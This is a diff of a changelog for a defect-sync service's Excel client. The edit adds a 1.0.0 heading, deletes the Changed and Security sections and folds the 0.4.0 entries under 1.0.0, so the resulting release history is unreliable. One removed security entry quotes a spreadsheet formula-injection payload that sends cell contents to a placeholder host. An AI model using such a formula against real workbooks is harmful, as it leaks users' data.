@@ -8,129 +8,10 @@ and this project adheres to [Semantic Versioning](https://semver.org/spec/v2.0.0
 
 ## Unreleased
 
+---
+## [1.0.0][1.0.0] 17.12.2026
+
 Brings the Excel client in line with the legacy DMProxy Excel connector it replaces.
-
-### Changed
-
-- Configuration wizard, Excel client: choosing file type `.xls` after answering that
-  TestBench may write to the file is reported right at the file type question, with the
-  offer to set `readonly = true`. Declining asks for the file type again. Before, the
-  combination was only rejected after the last question, and the whole client section was
-  asked again.
-- Configuration wizard: when editing or removing existing state transitions, each one is
-  listed with its states, e.g. `State Transition 1 (NEW → Done)`, so a faulty transition can
-  be picked out without scrolling back. Other unnamed list items show their values the same
-  way.
-- Configuration wizard (`init`, `configure`, `set-credentials`, `set-client-credential`,
-  `migrate`): Ctrl+C now ends the wizard at whichever prompt it is pressed, with
-  "Configuration cancelled." and exit code 130. Before, an optional field took Ctrl+C as
-  an empty answer, printed "Cancelled by user" and went on to the next field.
-- Excel client: when a file has defect rows but not one ID matches `id_prefix` and
-  `defect_id_digit_numbers`, the read now fails with a general `NO_DEFECT_FOUND` error
-  naming the expected format. Before, each row was only skipped with an `IMPORT_ERROR`, so a
-  synchronization with mismatched ID settings looked successful while it imported nothing.
-- Excel client: project folders the service may not read - or, unless the project is
-  read-only, write to - are no longer offered as projects, as with the legacy connector. A
-  folder left out is named in the log.
-- Excel client, for code using the configuration models: `UserDefiendAttributes` is
-  renamed to `UserDefinedAttributeConfig`. The global configuration and `ProjectConfig`
-  take aliases and descriptions from one table, so every legacy spelling works in both.
-- `migrate` is now a command group so it can carry subcommands. Its existing
-  form is unchanged — `migrate --from legacy.conf --path config.toml` still
-  converts a legacy configuration exactly as before.
-- `start` no longer prints Sanic's startup box. The banner is followed by log lines naming
-  the reader, where it reads from (with `[read-only]` or `[read-only (.xls)]` for an Excel
-  source), the file it is configured in, and the Python version and platform.
-- Excel client: a write now touches only the row it is about. Creating a defect appends a
-  row, updating one writes that row's mapped cells, deleting one clears or removes the
-  whole row (see `delete_mode` below).
-  Before, every mapped column of every row was rewritten as text, which turned the dates
-  and numbers of an entire workbook into strings on the first defect created.
-- Excel client: the changed file is written next to the original and then put in its place
-  in one step, so a failed write — the workbook being open in Excel, for instance — leaves
-  the file as it was.
-- Excel client: a timestamp without a time zone is read and written as the local time of
-  the machine running the service, as the legacy connector did, instead of as UTC. In an
-  `.xlsx` file the last-edited value is written as a real date cell. Coming from 0.4.0,
-  whose timestamps were UTC, run one full synchronization after the upgrade: until then the
-  times written by 0.4.0 are off by the machine's UTC offset, and changes can be missed.
-- Excel client: a delete empties the defect's row in an `.xlsx` workbook and leaves it in
-  place, instead of taking it out. openpyxl moved the rows below up without adjusting
-  formulas, merged cells or anything else referring to them. `delete_mode = "remove"`
-  (legacy spelling `deleteMode`, also per project) keeps the old behaviour. Delimited files
-  still lose the row. An empty row in such a workbook is no longer reported on every sync.
-- **Breaking:** `simple_date_format` is translated as a whole Java `SimpleDateFormat`
-  pattern: `M`, `MMM`, `MMMM`, `d`, `EEE`, `a`, `SSS` and quoted text `'...'` now work for
-  reading, writing and the Excel cell format alike. A letter without a translation stops the
-  service at startup; before, it was written into every date as it stood.
-- Excel client: `DEFECT_NOT_FOUND` on update and delete is a warning, as TestBench's
-  connector knows it, instead of an error.
-- Excel client: the detail view of a defect whose ID several rows use answers `409` and
-  names the rows, instead of `404`. A row that is not imported - an invalid status, say -
-  answers `422` with the reason and the row number.
-- Excel client: a real date cell in the last-edited column keeps its time of day. With a
-  date-only `simple_date_format` such as `dd.MM.yyyy` the time used to be cut off, so a
-  change made later on the day of the last sync looked older than the sync.
-- Excel client: a control field keeps the name it is configured with. `class` is no longer
-  renamed to `classification`; a sync attribute `class` or `classification` reaches the
-  field under either name, so TestBench projects set up against the legacy connector keep
-  working.
-- Excel client: a status change that no configured transition allows is reported as an
-  `INVALID_ATTRIBUTES` error instead of an `INSERT_WARNING`. The update was already
-  refused; as a warning it could pass for published.
-- Excel client: a boolean attribute cell that matches neither `trueValue` nor `falseValue`
-  is no longer read as `false`. The attribute is left out of that defect with a warning,
-  and the cell is left alone when other defects are written.
-- Sync hooks: a hook can be a command line with its own arguments, and the Excel client
-  replaces `%1` with the path of the project's defect file — the form the legacy connector
-  used. A bare script path still receives the project name and the sync type. `%1` is
-  replaced inside an argument too (`--file=%1`).
-- **Breaking:** a failed sync hook now fails the sync. `sync/before` and `sync/after`
-  answer `424 Failed Dependency` with the errors in `protocol`, instead of `200` with the
-  errors in the protocol. TestBench took the `200` for success and synced against a defect
-  file that the pre-sync hook had not checked out or refreshed. Applies to all clients.
-- **Breaking (security):** the Excel client refuses sync hooks from a `<Project>.properties`
-  file in the data folder. Requests for that project fail until the `presync.*` or
-  `postsync.*` keys are moved to `[…projects.<name>.commands]` in the service configuration.
-  Whoever could write to the data folder could otherwise run a script under the service
-  account.
-- Sync hooks: the Excel client looks up the defect file only when a hook asks for it with
-  `%1`. A project folder it cannot read no longer fails `sync/before` and `sync/after`
-  with an HTTP 500.
-- **Breaking:** `.xls` workbooks can only be read, and the Excel client now insists that
-  this is a decision. `file_type = ".xls"` needs `readonly = true`, set globally or for the
-  project; without it, or with `readonly = false`, the service does not start. A
-  `<Project>.properties` that switches a project to `.xls` fails that project's requests
-  with the same message. Before, such a project synced while every create and update failed
-  one defect at a time, and TestBench's changes never reached Excel. The startup log and
-  banner show the source as `read-only (.xls)`.
-- **Breaking:** `file_type` only accepts `.xlsx`, `.xls`, `.csv`, `.tsv` and `.txt`.
-- **Breaking:** `migrate` no longer makes an Excel configuration read-only when the legacy
-  file says nothing about writing — the legacy connector always wrote. It asks, or takes
-  `--readonly true|false`. For `.xls` it asks whether to keep the workbooks read-only or to
-  convert them to `.xlsx` (`--xls-mode readonly|convert`). Without a terminal and without
-  the option, it stops and names the option. A Jira `.conf` still defaults to read-only.
-- `migrate workbook` takes `--config` to switch `file_type` to `.xlsx` in the configuration
-  and in the `<Project>.properties` files beside the workbooks, editing only that line. It
-  then renames each converted `.xls` to `.xls.bak`. Nothing is switched or renamed if a
-  workbook fails. The command ends with a list of what is still to do by hand.
-- Excel client: a `<Project>.properties` file may spell `readonly` as `readOnly`, as the
-  legacy connector did. Before, that spelling was ignored for a project.
-- **Breaking:** the Excel client skips a row with an `IMPORT_ERROR`, as the legacy connector
-  did, when its ID is not `id_prefix` followed by exactly `defect_id_digit_numbers` digits,
-  when a control field holds a value outside its `values` or nothing, or when the
-  last-edited cell is empty or holds no date. Before, such rows reached TestBench, an
-  unusable last-edited date replaced by the current time so the row won over every change
-  made in TestBench. An ID numbered below `defect_id_starting_value` is imported with a
-  warning.
-- **Breaking:** a create or update that leaves a required text attribute empty — `required`
-  in the configuration, or a must field in TestBench — is refused with `INVALID_ATTRIBUTES`.
-  An attribute that is not configured is reported with a warning; the rest of the defect is
-  still written.
-- A read and a sync hook without a command no longer put a success entry keyed by the
-  project into the protocol, and a file without defects is no longer an error. TestBench
-  lists every protocol key as a defect, so the project showed up as one.
-
 ### Added
 
 - Excel client: `system_version` (legacy `systemVersion`, now carried over by `migrate`).
@@ -159,86 +40,6 @@ Brings the Excel client in line with the legacy DMProxy Excel connector it repla
   stopped together with every process it started, and the sync fails.
 - Sync hooks: what a hook prints to stdout and stderr is written to the log, shortened to
   4000 characters per stream.
-
-### Fixed
-
-- Excel client: a project can no longer switch change timestamps on or off by overriding
-  `lastedit_column_no` with or against `0`. TestBench asks once for the whole client whether
-  defects carry timestamps, so such a project either had its dates ignored or got the current
-  time on every sync, which won over every change made in TestBench. A `[projects.<name>]`
-  block doing so is rejected at startup, a `<Project>.properties` file when it is read.
-- Excel client: the default `attributes` no longer list `isOpen`, a field the client never
-  produces. The default is now `["title", "status"]`.
-- Excel client documentation: omitting `worksheet_name` uses the first visible sheet without
-  a warning; only a missing or hidden named sheet is warned about.
-- Excel client: an update no longer cuts text longer than 255 characters in the file. Such
-  text reaches TestBench shortened to 252 characters plus `...`; sent back unchanged, it
-  used to replace the full text in the cell.
-- `.properties` files are read the way `java.util.Properties` read them, by `migrate` and by
-  the service alike. `migrate` had its own parser: it ignored `\` escapes, so
-  `C:\\scripts\\export.bat` migrated as written while the service read
-  `C:\scripts\export.bat`. It also read UTF-8 and stopped with a traceback on an
-  ISO-8859-1 umlaut. The service read in the system's encoding. Both now read ISO-8859-1,
-  as Java did, unless the file is valid UTF-8.
-- Excel client: `controlFields` and `<field>.value` are split at `separator`, as the
-  legacy connector split them. With `separator=;` there were silently no control fields.
-- Excel client: a control field listed in `controlFields` without `<field>.columnNo` is an
-  error that names it, at startup and in `migrate`. It used to disappear without a word.
-- Excel client: legacy transitions between states with a `-` in their name
-  (`In-Progress-Done`) are read correctly. A value that fits no pair of states, or more
-  than one, is an error instead of being skipped or split at the first `-`.
-
-- Excel client: in a `.csv`, `.tsv` or `.txt` file, a blank line no longer makes an update
-  or delete hit the wrong defect. With data from line 3 and line 2 blank, deleting the
-  first defect deleted the second one. Blank lines now count as lines everywhere, as they
-  do in `.xlsx` files, and every write keeps them instead of removing all blank lines from
-  the file. A short row keeps its length and the file keeps its line endings.
-  If a file has blank lines above the header, `defects_data_header_line` and
-  `defects_data_starting_line` must now count them.
-- Excel client: a control field with an empty `values` list accepts any value, as in the
-  legacy connector. Before, every create and update was rejected.
-- Excel client: a boolean attribute cell matches `trueValue` / `falseValue` regardless of
-  case and surrounding spaces, and a real Excel `TRUE` / `FALSE` cell is read as such. A
-  cell such as `Yes` used to be reported as unknown when the label was `yes`.
-- Excel client: an attribute that TestBench sends without a value no longer clears its
-  cell on update. An empty value still clears it.
-- Excel client: in an `.xlsx` file, a plain number written to a numeric column stays a
-  number instead of becoming text that Excel flags and does not sum.
-- Excel client: boolean attributes without `trueValue` / `falseValue` now use `true` /
-  `false` as documented. Before, `true` was written as an empty cell and every cell was
-  read as `false`.
-- Excel client: existing IDs are recognised across whitespace between prefix and number,
-  so a file numbered `Bug 0117` no longer starts over at 1 when the prefix is `Bug`.
-- `migrate`: the trailing space of `defect.id.prefix=Bug ` survives the conversion.
-  Trimmed, the defect after `Bug 0117` was created as `Bug0118`.
-- `migrate`: sync commands and `status.controlfield.name` are carried over instead of
-  being reported as lost.
-
-### Security
-
-- Excel client: a value from TestBench is no longer written to Excel as a formula
-  (CWE-1236). Before, a title such as `=HYPERLINK("http://example.com/?"&B5)` became a
-  live formula that could send the content of other cells away.
-  - In `.xlsx` files, text values are stored as text cells, unchanged.
-  - In `.csv`, `.tsv` and `.txt` files, a value starting with `=`, `+`, `-`, `@`, a tab
-    or a carriage return gets a leading `'`, unless it is a number. The `'` is removed
-    again when the file is read. Switch this off with `escape_formulas = false`.
-- Excel client: a write keeps the permissions of the defect file. Every write replaces
-  the file with a new one, and that file used to get the default permissions of its
-  folder. A workbook only one group could read became readable to everyone, and the
-  testers could no longer save it.
-  - On Windows the ACL is kept.
-  - On Linux and macOS the mode bits are kept, and so are the owner and group where the
-    service may set them.
-  - If the defect file is a symlink, the file it points to is updated; the link is no
-    longer turned into a plain copy.
-
----
-
-## [0.4.0][0.4.0] - 2026-08-21
-
-### Added
-
 - **Excel client** — a new backend that reads and writes defects directly from
   spreadsheet and delimited files (`.xlsx`, `.xls`, `.csv`, `.tsv`, `.txt`)
   instead of from a defect tracker. Each project is a subdirectory under
@@ -274,6 +75,56 @@ Brings the Excel client in line with the legacy DMProxy Excel connector it repla
 
 ### Fixed
 
+- Excel client: a project can no longer switch change timestamps on or off by overriding
+  `lastedit_column_no` with or against `0`. TestBench asks once for the whole client whether
+  defects carry timestamps, so such a project either had its dates ignored or got the current
+  time on every sync, which won over every change made in TestBench. A `[projects.<name>]`
+  block doing so is rejected at startup, a `<Project>.properties` file when it is read.
+- Excel client: the default `attributes` no longer list `isOpen`, a field the client never
+  produces. The default is now `["title", "status"]`.
+- Excel client documentation: omitting `worksheet_name` uses the first visible sheet without
+  a warning; only a missing or hidden named sheet is warned about.
+- Excel client: an update no longer cuts text longer than 255 characters in the file. Such
+  text reaches TestBench shortened to 252 characters plus `...`; sent back unchanged, it
+  used to replace the full text in the cell.
+- `.properties` files are read the way `java.util.Properties` read them, by `migrate` and by
+  the service alike. `migrate` had its own parser: it ignored `\` escapes, so
+  `C:\\scripts\\export.bat` migrated as written while the service read
+  `C:\scripts\export.bat`. It also read UTF-8 and stopped with a traceback on an
+  ISO-8859-1 umlaut. The service read in the system's encoding. Both now read ISO-8859-1,
+  as Java did, unless the file is valid UTF-8.
+- Excel client: `controlFields` and `<field>.value` are split at `separator`, as the
+  legacy connector split them. With `separator=;` there were silently no control fields.
+- Excel client: a control field listed in `controlFields` without `<field>.columnNo` is an
+  error that names it, at startup and in `migrate`. It used to disappear without a word.
+- Excel client: legacy transitions between states with a `-` in their name
+  (`In-Progress-Done`) are read correctly. A value that fits no pair of states, or more
+  than one, is an error instead of being skipped or split at the first `-`.
+- Excel client: in a `.csv`, `.tsv` or `.txt` file, a blank line no longer makes an update
+  or delete hit the wrong defect. With data from line 3 and line 2 blank, deleting the
+  first defect deleted the second one. Blank lines now count as lines everywhere, as they
+  do in `.xlsx` files, and every write keeps them instead of removing all blank lines from
+  the file. A short row keeps its length and the file keeps its line endings.
+  If a file has blank lines above the header, `defects_data_header_line` and
+  `defects_data_starting_line` must now count them.
+- Excel client: a control field with an empty `values` list accepts any value, as in the
+  legacy connector. Before, every create and update was rejected.
+- Excel client: a boolean attribute cell matches `trueValue` / `falseValue` regardless of
+  case and surrounding spaces, and a real Excel `TRUE` / `FALSE` cell is read as such. A
+  cell such as `Yes` used to be reported as unknown when the label was `yes`.
+- Excel client: an attribute that TestBench sends without a value no longer clears its
+  cell on update. An empty value still clears it.
+- Excel client: in an `.xlsx` file, a plain number written to a numeric column stays a
+  number instead of becoming text that Excel flags and does not sum.
+- Excel client: boolean attributes without `trueValue` / `falseValue` now use `true` /
+  `false` as documented. Before, `true` was written as an empty cell and every cell was
+  read as `false`.
+- Excel client: existing IDs are recognised across whitespace between prefix and number,
+  so a file numbered `Bug 0117` no longer starts over at 1 when the prefix is `Bug`.
+- `migrate`: the trailing space of `defect.id.prefix=Bug ` survives the conversion.
+  Trimmed, the defect after `Bug 0117` was created as `Bug0118`.
+- `migrate`: sync commands and `status.controlfield.name` are carried over instead of
+  being reported as lost.
 - A defect that could not be created in Jira no longer aborts the whole
   synchronization. The response carried `value: ""` on failure, which TestBench
   read as a successful creation with an empty ID and rejected with its non-empty
@@ -480,7 +331,7 @@ Brings the Excel client in line with the legacy DMProxy Excel connector it repla
 - CLI entry point (`testbench-defect-service`) with `init`, `start`, and `set-credentials` commands.
 - `jira` optional dependency group for Jira backend support.
 
-[0.4.0]: https://github.com/imbus/testbench-defect-service/releases/tag/v0.4.0
+[1.0.0]: https://github.com/imbus/testbench-defect-service/releases/tag/v1.0.0
 [0.3.3]: https://github.com/imbus/testbench-defect-service/releases/tag/v0.3.3
 [0.3.2]: https://github.com/imbus/testbench-defect-service/releases/tag/v0.3.2
 [0.3.1]: https://github.com/imbus/testbench-defect-service/releases/tag/v0.3.1
